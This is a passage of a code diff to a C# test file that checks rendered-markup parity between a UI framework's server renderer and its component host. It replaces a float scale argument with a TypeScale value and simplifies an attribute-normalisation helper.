     /// component from what its position built rather than building it again, which is what a host that
     /// draws more than once needs: a component test, and the server's owner of a request, whose prefetch
-    /// rounds are frames. Its first frame must be the markup <see cref="WebRealizer.Lower(VisualNode, IAppTheme, float, StyleSink?, Density, ComponentBoundary?)"/> writes,
+    /// rounds are frames. Its first frame must be the markup <see cref="WebRealizer.Lower(VisualNode, IAppTheme, TypeScale?, StyleSink?, Density, ComponentBoundary?)"/> writes,
     /// byte for byte, at every size class: an arm the element does not hold lowers as it always did.
     /// The markup is compared whole, not canonically, so attribute order counts.
     /// <para>
@@ -1001,7 +1198,7 @@ public class ComponentParityFixtureTests
             foreach (var ((name, drawnOnce, _), (_, framed, _)) in Cases().Zip(Cases()))
             {
                 // Both atomized, as the server lowers either: the one drawn once with no frame at all.
-                var once = HtmlRenderer.RenderNode(WebRealizer.Lower(drawnOnce, Theme, 1f, new StyleSink()).Render());
+                var once = HtmlRenderer.RenderNode(WebRealizer.Lower(drawnOnce, Theme, TypeScale.None, new StyleSink()).Render());
 
                 var host = new MarkupHost(Theme);
                 host.Build(framed);
@@ -1032,9 +1229,9 @@ public class ComponentParityFixtureTests
     {
         HtmlElement Lower()
         {
-            if (linkPolicy is null) return WebRealizer.Lower(node, Theme, 1f, new StyleSink());
+            if (linkPolicy is null) return WebRealizer.Lower(node, Theme, TypeScale.None, new StyleSink());
             var channels = new RenderChannels(Theme, linkPolicy: linkPolicy);
-            var lowered = MarkupHost.DrawOnce(node, Theme, 1f, channels);
+            var lowered = MarkupHost.DrawOnce(node, Theme, TypeScale.None, channels);
             // A render declares its paint servers beside the page, where the twin writes them inline:
             // a case in a language compares its links, so it paints with none.
             channels.Gradients.IsEmpty.Should().BeTrue("a case lowered in a language paints with no gradient");
@@ -1060,13 +1257,7 @@ public class ComponentParityFixtureTests
         }
     }
 
-    /// <summary>
-    /// A generated ID reduced to its shape. An anchored panel's id is a HASH, and the two sides
-    /// hash different inputs — safe today only because an open panel never comes from SSR, so the
-    /// two never meet in one document. Comparing the hashes would fail on a difference the product
-    /// allows; NOT comparing them would hide a reference that points at nothing, so
-    /// <see cref="ReferencesResolve"/> checks that separately, on the un-normalised tree.
-    /// </summary>
+    /// <summary>An attribute's value as the two sides are compared by it.</summary>
     private static string Normalize(string attribute, string value)
     {
         // CLASS is compared as a SET. Attribute order does not enter the CSS cascade — the
@@ -1077,7 +1268,7 @@ public class ComponentParityFixtureTests
         if (attribute == "class")
             value = string.Join(' ', value.Split(' ', StringSplitOptions.RemoveEmptyEntries)
                 .OrderBy(name => name, StringComparer.Ordinal));
-        return System.Text.RegularExpressions.Regex.Replace(value, @"eq-panel-[a-z0-9]+", "eq-panel-#");
+        return value;
     }
 
     /// <summary>Every ARIA reference in the tree points at an id the tree HAS. A dangling
